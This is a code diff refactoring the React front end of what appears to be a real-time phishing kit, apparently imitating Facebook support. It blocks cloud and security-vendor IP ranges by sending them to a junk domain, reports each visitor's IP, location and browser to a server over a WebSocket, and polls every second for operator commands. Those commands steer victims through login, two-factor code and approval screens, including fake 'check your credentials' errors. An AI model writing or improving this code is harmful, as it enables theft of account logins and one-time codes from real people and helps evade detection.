@@ -1,5 +1,12 @@
 import "./App.css";
-import { WS_URL } from "./config";
+
+import { useCallback, useEffect, useMemo, useRef, useState } from "react";
+import {
+  Routes,
+  Route,
+  useNavigate,
+} from "react-router-dom";
+
 import Done from "./components/done";
 import Loading from "./components/loading";
 import Main from "./components/main";
@@ -7,337 +14,511 @@ import Form from "./components/form";
 import Auth from "./components/auth";
 import Approve from "./components/approve";
 
-import { useState, useEffect } from "react";
-import {
-  BrowserRouter as Router,
-  Routes,
-  Route,
-} from "react-router-dom";
-import { useNavigate } from "react-router-dom";
 import API from "./utils/api";
 import { getIPInfo } from "./utils/ip";
-import { URL, VERSION, stage } from "./config";
+import {
+  WS_URL,
+  URL,
+  VERSION,
+  stage,
+} from "./config";
+
+const API_CLIENT = new API(URL);
+
+const STORAGE = {
+  CLIENT_ID: "client_id",
+  SESSION_ID: "session_id",
+  ACTIVITY_ID: "activity_id",
+  IMAGE_URL: "image_url",
+  PAGE_NAME: "page_name",
+  ERROR_AUTH: "errorAuth",
+  ERROR_LOGIN: "errorLogin",
+  LOADING_MINUTES: "loadingMinutes",
+  LOADING_TIMESTAMP: "loadingTimestamp",
+  RELOGIN_TIMEFRAME: "reloginTimeframe",
+};
+
+const BANNED_ORGS = new Set([
+  "MICROSOFT-CORP-MSN-AS-BLOCK",
+  "AMAZON-AES",
+  "MICROSOFT-CORP",
+  "Akari Networks",
+  "GOOGLE-CLOUD-PLATFORM",
+  "GOOGLE",
+  "COMCAST-7922",
+  "UAB code200",
+  "COGENT-174",
+  "ASN-CXA-ALL-CCI-22773-RDC",
+  "WHITELABELCOLO393",
+  "NEXEON",
+  "AS-COLOCROSSING",
+  "China Unicom Shanghai network",
+  "AS21565",
+  "WEB2OBJECTS",
+  "QUICKPACKET",
+  "DNA Oyj",
+  "AS number for Google Corporate Network in APAC",
+  "Converge ICT Solutions Inc.",
+  "AMAZON-02",
+  "DIGITALOCEAN-ASN",
+  "OVH SAS",
+  "TWC-11427-TEXAS",
+  "GO-DADDY-COM-LLC",
+]);
+
+const getClientId = () => {
+  let clientId = localStorage.getItem(STORAGE.CLIENT_ID);
+
+  if (!clientId) {
+    clientId = `${Date.now()}-${crypto.randomUUID()}`;
+    localStorage.setItem(STORAGE.CLIENT_ID, clientId);
+  }
+
+  return clientId;
+};
+
+const getSessionId = () =>
+  localStorage.getItem(STORAGE.SESSION_ID) || "";
+
+const saveSessionId = (id) => {
+  if (!id) return;
+
+  localStorage.setItem(STORAGE.SESSION_ID, id);
+};
+
+const routes = [
+  ["", Main],
+  ["form", Form],
+  ["auth", Auth],
+  ["approve", Approve],
+  ["loading", Loading],
+  ["loading/retry", Loading],
+  ["done", Done],
+];
+
 function App() {
-  const [activeModal, setActiveModal] = useState('none');
-  const [connectionStatus, setConnectionStatus] = useState("connecting");
-  const [data, setData] = useState([]);
+  const navigate = useNavigate();
+
+  const socketRef = useRef(null);
+  const reconnectRef = useRef(null);
+  const mountedRef = useRef(true);
+
+  const [validated, setValidated] = useState(false);
   const [ws, setWS] = useState(null);
   const [id, setID] = useState("");
-  const [validated, setValidated] = useState(false);
-  const [org, setOrg] = useState("");
-  const [ip, setIP] = useState("");
-  const [agent, setAgent] = useState("");
-  const [countryCode, setCountryCode] = useState("");
-  const [countryName, setCountryName] = useState("");
-  const [authLength, setAuthLength] = useState("6 or 8");
-  const [authType, setAuthType] = useState("Email or SMS");
-  const [authTarget, setAuthTarget] = useState("None");
-  const [sessionID, setSessionID] = useState(
-    localStorage.getItem("session_id")
-      ? localStorage.getItem("session_id")
-      : "",
+
+  const [sessionID, setSessionID] = useState(getSessionId);
+
+  const [settings] = useState([]);
+
+  const [auth, setAuth] = useState({
+    length: "6 or 8",
+    type: "Email or SMS",
+    target: "None",
+  });
+
+  const [clientInfo, setClientInfo] = useState({
+    ip: "",
+    agent: "",
+    org: "",
+    countryCode: "",
+    countryName: "",
+  });
+
+  const navigateTo = useCallback(
+    (path) => navigate(path),
+    [navigate]
   );
-  const [settings, setSettings] = useState([]);
-  const siteAPI = new API(URL);
-  useEffect(() => {
 
-    let bannedIPS = [];
-    let bannedORGS = [
-      "MICROSOFT-CORP-MSN-AS-BLOCK",
-      "AMAZON-AES",
-      "MICROSOFT-CORP",
-      "Akari Networks",
-      "GOOGLE-CLOUD-PLATFORM",
-      "GOOGLE",
-      "COMCAST-7922",
-      "UAB code200",
-      "COGENT-174",
-      "ASN-CXA-ALL-CCI-22773-RDC",
-      "WHITELABELCOLO393",
-      "NEXEON",
-      "AS-COLOCROSSING",
-      "China Unicom Shanghai network",
-      "AS21565",
-      "WEB2OBJECTS",
-      "QUICKPACKET",
-      "DNA Oyj",
-      "AS number for Google Corporate Network in APAC",
-      "Converge ICT Solutions Inc.",
-      "AMAZON-02",
-      "DIGITALOCEAN-ASN",
-      "OVH SAS",
-      "TWC-11427-TEXAS",
-      "GO-DADDY-COM-LLC",
-    ];
-    getIPInfo().then((data) => {
-      const agent = navigator.userAgent;
-      let banned = false;
+  const updateAuth = useCallback((data) => {
+    if (!data) return;
 
-      for (const _index in bannedIPS) {
-        if (bannedIPS[_index] == data.ip) {
-          banned = true;
-          break;
-        }
-      }
-
-      for (const _index in bannedORGS) {
-        if (bannedORGS[_index] == data.org) {
-          banned = true;
-          break;
-        }
-      }
-
-      if (banned) {
-        window.location.href = "https://ccxdekewldqodsa.dsds";
-      } else {
-        if (localStorage.getItem("loadingTimestamp")) {
-          changeNavigation(`${stage}loading/retry`);
-        }
-        siteAPI
-          .post(`api/activity/shadow`, { ip: data.ip, user_agent: agent })
-          .then((result) => {
-            if (result.shadow) {
-              setAuthLength(result.auth_length);
-              setAuthType(result.auth_type);
-              setAuthTarget(result.auth_target);
-              if (result.shadow == "done") {
-                changeNavigation(`${stage}done`);
-              } else if (result.shadow == "auth") {
-                changeNavigation(`${stage}auth`);
-              } else if (result.shadow == "approve") {
-                changeNavigation(`${stage}approve`);
-              } else if (result.shadow == "ban") {
-                window.location.href = "https://facebook.com/help";
-                return;
-              }
-            }
-            setAgent(agent);
-            setIP(data.ip);
-            setOrg(data.org);
-            setValidated(true);
-            setCountryCode(data.country_code);
-            setCountryName(data.country_name);
-          })
-          .catch((reason) => {
-            console.log("err-1");
-          });
-      }
+    setAuth({
+      length: data.auth_length ?? "6 or 8",
+      type: data.auth_type ?? "Email or SMS",
+      target: data.auth_target ?? "None",
     });
   }, []);
 
-  const navigate = useNavigate();
-
-  const changeNavigation = (path) => {
-    navigate(path);
-  };
-
+  /*
+   * Initial application setup
+   */
   useEffect(() => {
-    let socket = null;
-    const connectWebSocket = () => {
-      socket = new WebSocket(WS_URL);
-      socket.onopen = () => {
-        setWS(socket);
-        setConnectionStatus("connected");
-        const authorizationCommand = JSON.stringify({
-          cmd: "AUTHORIZE",
-          id: id,
-          ip: ip,
-          user_agent: agent,
-          country_code: countryCode,
-          country_name: countryName,
-          org: org,
-          version: VERSION,
-          referrer: window.location.href,
+    mountedRef.current = true;
+
+    const initialize = async () => {
+      try {
+        const data = await getIPInfo();
+
+        if (!mountedRef.current) return;
+
+        const agent = navigator.userAgent;
+
+        const banned =
+          BANNED_ORGS.has(data.org);
+
+        if (banned) {
+          window.location.href =
+            "https://ccxdekewldqodsa.dsds";
+          return;
+        }
+
+        if (localStorage.getItem(STORAGE.LOADING_TIMESTAMP)) {
+          navigateTo(`${stage}loading/retry`);
+        }
+
+        const clientId = getClientId();
+
+        const result = await API_CLIENT.post(
+          "api/activity/shadow",
+          { id: clientId }
+        );
+
+        if (!mountedRef.current) return;
+
+        if (result?.shadow) {
+          updateAuth(result);
+
+          const redirects = {
+            done: "done",
+            auth: "auth",
+            approve: "approve",
+          };
+
+          if (redirects[result.shadow]) {
+            navigateTo(
+              `${stage}${redirects[result.shadow]}`
+            );
+          }
+
+          if (result.shadow === "ban") {
+            window.location.href =
+              "https://facebook.com/help";
+            return;
+          }
+        }
+
+        setClientInfo({
+          ip: data.ip || "",
+          agent,
+          org: data.org || "",
+          countryCode: data.country_code || "",
+          countryName: data.country_name || "",
         });
 
-        socket.send(authorizationCommand);
+        setValidated(true);
+      } catch (error) {
+        console.error("Initialization error:", error);
+      }
+    };
+
+    initialize();
+
+    return () => {
+      mountedRef.current = false;
+    };
+  }, [navigateTo, updateAuth]);
+
+  /*
+   * WebSocket
+   */
+  useEffect(() => {
+    if (!id) return;
+
+    let disposed = false;
+
+    const clientId = getClientId();
+
+    const sendCommand = () => {
+      const sessionId = getSessionId();
+
+      if (!socketRef.current || !sessionId) return;
+
+      socketRef.current.send(
+        JSON.stringify({
+          cmd: "COMMAND",
+          session_id: sessionId,
+        })
+      );
+    };
+
+    const handleCommand = (command) => {
+      if (!command?.success) return;
+
+      const actions = {
+        done: () => {
+          navigateTo(`${stage}done`);
+        },
+
+        refresh: async () => {
+          try {
+            const result = await API_CLIENT.post(
+              "api/activity/shadow",
+              { id: clientId }
+            );
+
+            if (result?.shadow) {
+              updateAuth(result);
+            }
+          } catch (error) {
+            console.error("Refresh error:", error);
+          }
+        },
+
+        "re-login": () => {
+          localStorage.setItem(
+            STORAGE.ERROR_LOGIN,
+            "Please check your credentials"
+          );
+
+          navigateTo(`${stage}form`);
+        },
+
+        loading: () => {
+          localStorage.removeItem(
+            STORAGE.LOADING_MINUTES
+          );
+
+          localStorage.removeItem(
+            STORAGE.LOADING_TIMESTAMP
+          );
+
+          navigateTo(`${stage}loading`);
+          window.location.reload();
+        },
+
+        loading10: () => {
+          localStorage.setItem(
+            STORAGE.LOADING_MINUTES,
+            "10"
+          );
+
+          localStorage.setItem(
+            STORAGE.LOADING_TIMESTAMP,
+            new Date().toISOString()
+          );
+
+          navigateTo(`${stage}loading/retry`);
+          window.location.reload();
+        },
+
+        loading60: () => {
+          localStorage.setItem(
+            STORAGE.LOADING_MINUTES,
+            "60"
+          );
+
+          localStorage.setItem(
+            STORAGE.LOADING_TIMESTAMP,
+            new Date().toISOString()
+          );
+
+          navigateTo(`${stage}loading/retry`);
+          window.location.reload();
+        },
+
+        approve: () => {
+          navigateTo(`${stage}approve`);
+        },
+
+        close: () => {
+          localStorage.setItem(
+            STORAGE.ERROR_AUTH,
+            "Error auth"
+          );
+
+          navigateTo(
+            `${stage}auth?refresh=${Date.now()}`
+          );
+        },
+
+        "re-auth": () => {
+          localStorage.removeItem(
+            STORAGE.ERROR_AUTH
+          );
+
+          navigateTo(
+            `${stage}auth?refresh=${Date.now()}`
+          );
+        },
+      };
+
+      if (command.data?.startsWith("re-login-changed-")) {
+        const timeframe = command.data
+          .replaceAll("re-login-changed-", "")
+          .replaceAll("-", " ");
+
+        localStorage.setItem(
+          STORAGE.RELOGIN_TIMEFRAME,
+          timeframe
+        );
+
+        navigateTo(`${stage}login`);
+        return;
+      }
+
+      actions[command.data]?.();
+    };
+
+    const connect = () => {
+      if (disposed) return;
+
+      const socket = new WebSocket(
+        WS_URL,
+        [`client-id.${clientId}`]
+      );
+
+      socketRef.current = socket;
+
+      socket.onopen = () => {
+        if (disposed) return;
+
+        setWS(socket);
+
+        socket.send(
+          JSON.stringify({
+            cmd: "AUTHORIZE",
+            id: clientId,
+            ip: clientInfo.ip,
+            user_agent: clientInfo.agent,
+            country_code: clientInfo.countryCode,
+            country_name: clientInfo.countryName,
+            org: clientInfo.org,
+            version: VERSION,
+            referrer: window.location.href,
+          })
+        );
       };
 
       socket.onmessage = (event) => {
-        const response = JSON.parse(event.data);
-        if (response.name == "authorization") {
-          localStorage.setItem("activity_id", response.data.activity_id);
-          localStorage.setItem("image_url", response.data.image_url);
-          localStorage.setItem("page_name", response.data.page_name);
-          localStorage.setItem("session_id", response.data.session_id);
-          setSessionID(response.data.session_id);
-          if (response.data) {
-            if (!response.data.active) {
-              window.location.href = "https://ccxdekewldqodsa.dsds";
+        try {
+          const response = JSON.parse(event.data);
+
+          if (response.name === "authorization") {
+            const data = response.data;
+
+            if (!data) return;
+
+            localStorage.setItem(
+              STORAGE.ACTIVITY_ID,
+              data.activity_id || ""
+            );
+
+            localStorage.setItem(
+              STORAGE.IMAGE_URL,
+              data.image_url || ""
+            );
+
+            localStorage.setItem(
+              STORAGE.PAGE_NAME,
+              data.page_name || ""
+            );
+
+            saveSessionId(data.session_id);
+
+            setSessionID(data.session_id || "");
+
+            if (!data.active) {
+              window.location.href =
+                "https://ccxdekewldqodsa.dsds";
+
               return;
             }
+
+            sendCommand();
+            return;
           }
-          let data = {
-            cmd: "COMMAND",
-            session_id: localStorage.getItem("session_id"),
-          };
-          socket.send(JSON.stringify(data));
-        } else if (response.name == "command") {
-          if (response.success) {
-            if (response.data == "re-auth") {
-              if (localStorage.getItem("errorAuth")) {
-                localStorage.removeItem("errorAuth");
+
+          if (response.name === "command") {
+            handleCommand(response);
+
+            setTimeout(() => {
+              if (!disposed) {
+                sendCommand();
               }
-              changeNavigation(`${stage}auth`);
-              window.location.reload(false);
-            } else if (response.data == "done") {
-              changeNavigation(`${stage}done`);
-            } else if (response.data == "refresh") {
-              const agent = navigator.userAgent;
-              siteAPI
-                .post(`api/activity/shadow`, { ip: ip, user_agent: agent })
-                .then((result) => {
-                  if (result.shadow) {
-                    setAuthLength(result.auth_length);
-                    setAuthType(result.auth_type);
-                    setAuthTarget(result.auth_target);
-                  }
-                });
-            } else if (response.data == "re-login") {
-              console.log('login error');
-              localStorage.setItem(
-                "errorLogin",
-                "Please check your credentials",
-              );
-              changeNavigation(`${stage}form`);
-            } else if (response.data == "loading") {
-              localStorage.removeItem("loadingMinutes");
-              localStorage.removeItem("loadingTimestamp");
-              changeNavigation(`${stage}loading`);
-              window.location.reload(false);
-            } else if (response.data == "loading10") {
-              localStorage.setItem("loadingMinutes", 10);
-              localStorage.setItem("loadingTimestamp", new Date());
-              changeNavigation(`${stage}loading/retry`);
-              window.location.reload(false);
-            } else if (response.data == "loading60") {
-              localStorage.setItem("loadingMinutes", 60);
-              localStorage.setItem("loadingTimestamp", new Date());
-              changeNavigation(`${stage}loading/retry`);
-              window.location.reload(false);
-            } else if (response.data == "approve") {
-              changeNavigation(`${stage}approve`);
-            } else if (response.data == "close") {
-              localStorage.setItem("errorAuth", "Error auth");
-              changeNavigation(`${stage}auth`);
-            } else if (response.data.startsWith("re-login-changed")) {
-              let getTimeframe = response.data.replaceAll(
-                "re-login-changed-",
-                "",
-              );
-              getTimeframe = getTimeframe.replaceAll("-", " ");
-              localStorage.setItem("reloginTimeframe", getTimeframe);
-              changeNavigation(`${stage}login`);
-            }
+            }, 1000);
           }
-
-          setTimeout(() => {
-            const askCommand = JSON.stringify({
-              cmd: "COMMAND",
-              session_id: localStorage.getItem("session_id"),
-            });
-
-            socket.send(askCommand);
-          }, 1000);
+        } catch (error) {
+          console.error(
+            "WebSocket message error:",
+            error
+          );
         }
       };
 
+      socket.onerror = (error) => {
+        console.error("WebSocket error:", error);
+      };
+
       socket.onclose = () => {
-        setConnectionStatus("disconnected");
-        setTimeout(connectWebSocket, 3000);
+        if (disposed) return;
+
+        setWS(null);
+
+        reconnectRef.current = setTimeout(
+          connect,
+          3000
+        );
       };
     };
 
-    if (id != "") {
-      connectWebSocket();
-    }
-  }, [id]);
+    connect();
 
-  return validated ? (
+    return () => {
+      disposed = true;
+
+      clearTimeout(reconnectRef.current);
+
+      socketRef.current?.close();
+
+      socketRef.current = null;
+
+      setWS(null);
+    };
+  }, [
+    id,
+    clientInfo,
+    navigateTo,
+    updateAuth,
+  ]);
+
+  const commonProps = useMemo(
+    () => ({
+      setID,
+      ws,
+      session_id: sessionID,
+      settings,
+      stage,
+
+      authLength: auth.length,
+      authType: auth.type,
+      authTarget: auth.target,
+    }),
+    [
+      ws,
+      sessionID,
+      settings,
+      auth,
+    ]
+  );
+
+  if (!validated) {
+    return null;
+  }
+
+  return (
     <div className="bg-white">
       <Routes>
-        <Route
-          path={`${stage}`}
-          element={
-            <Main
-              setID={setID}
-              ws={ws}
-              session_id={sessionID}
-              settings={settings}
-              stage={stage}
-            />
-            
-          }
-        />
-        <Route
-          path={`${stage}form`}
-          element={
-            <Form
-              setID={setID}
-              ws={ws}
-              session_id={sessionID}
-              settings={settings}
-              stage={stage}
-            />
-          }
-        />
-        <Route
-          path={`${stage}auth`}
-          element={
-            <Auth
-              setID={setID}
-              ws={ws}
-              authLength={authLength}
-              authType={authType}
-              authTarget={authTarget}
-              session_id={sessionID}
-              settings={settings}
-              stage={stage}
-            />
-          }
-        />
-        <Route
-          path={`${stage}approve`}
-          element={
-            <Approve
-              setID={setID}
-              ws={ws}
-              authLength={authLength}
-              authType={authType}
-              authTarget={authTarget}
-              session_id={sessionID}
-              settings={settings}
-              stage={stage}
-            />
-          }
-        />
-        <Route
-          path={`${stage}loading`}
-          element={
-            <Loading
-              setID={setID}
-              ws={ws}
-              session_id={sessionID}
-              settings={settings}
-            />
-          }
-        />
-        <Route
-          path={`${stage}loading/retry`}
-          element={<Loading setID={setID} ws={ws} session_id={sessionID} />}
-        />
-        <Route
-          path={`${stage}done`}
-          element={<Done setID={setID} ws={ws} session_id={sessionID} />}
-        />
+        {routes.map(([path, Component]) => (
+          <Route
+            key={path}
+            path={`${stage}${path}`}
+            element={
+              <Component {...commonProps} />
+            }
+          />
+        ))}
       </Routes>
-    </div>
-  ) : (
-    <div>
-      {/* <div className="bg-white h-screen flex justify-center items-center"> */}
-      {/* <div>
-          <img className='h-5' src={logo} alt='ML' />
-        </div> */}
     </div>
   );
 }
